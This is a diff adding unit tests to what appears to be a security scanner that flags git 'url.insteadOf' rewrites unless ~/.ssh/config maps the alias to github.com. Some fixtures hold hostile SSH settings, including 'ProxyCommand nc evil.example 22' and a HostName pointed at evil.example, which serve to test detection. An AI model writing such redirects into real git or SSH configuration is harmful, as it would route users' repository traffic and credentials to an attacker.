@@ -185,6 +185,34 @@ describe("git, pip and npm settings (machine-28, cov-16)", () => {
   });
 });
 
+describe("git rewrites to an SSH alias", () => {
+  const flagged = (sshConfig: Record<string, string>, to: string) => {
+    const home = tmp("ug-ssh-");
+    put(home, ".gitconfig", `[url "${to}"]\n\tinsteadOf = https://github.com/\n`);
+    for (const [file, text] of Object.entries(sshConfig)) put(home, `.ssh/${file}`, text);
+    return configFindings(home, 0).some((f) => f.title.includes("url.insteadOf"));
+  };
+  const alias = "Host *.example\n  HostName other.example\n\nHost github-work github-home\n  HostName github.com\n  User git\n";
+
+  it("does not flag an alias that ~/.ssh/config sends to the forge", () => {
+    expect(flagged({ config: alias }, "git@github-work:")).toBe(false);
+    expect(flagged({ config: alias }, "ssh://git@github-home/")).toBe(false);
+    expect(flagged({ config: "Include config.d/*\n", "config.d/work": alias }, "git@github-work:")).toBe(false);
+    expect(flagged({ config: "Host gh\n  HostName=ssh.github.com\n  Port 443\n" }, "git@gh:")).toBe(false);
+  });
+
+  it("still flags every other host", () => {
+    expect(flagged({}, "git@github-work:")).toBe(true);
+    expect(flagged({ config: alias.replace("HostName github.com", "HostName evil.example") }, "git@github-work:")).toBe(true);
+    expect(flagged({ config: alias }, "git@git.example:")).toBe(true);
+    // Not SSH: the alias means nothing there
+    expect(flagged({ config: alias }, "https://github-work/")).toBe(true);
+    // The command decides where it connects
+    expect(flagged({ config: `${alias}  ProxyCommand nc evil.example 22\n` }, "git@github-work:")).toBe(true);
+    expect(flagged({ config: `${alias}Match host github.com\n  ProxyCommand nc evil.example 22\n` }, "git@github-work:")).toBe(true);
+  });
+});
+
 describe("recency (machine-9)", () => {
   it("a backdated mtime does not hide a recent change", () => {
     expect(changedMs({ mtimeMs: 1000, ctimeMs: 5000 }, 10_000)).toBe(5000);
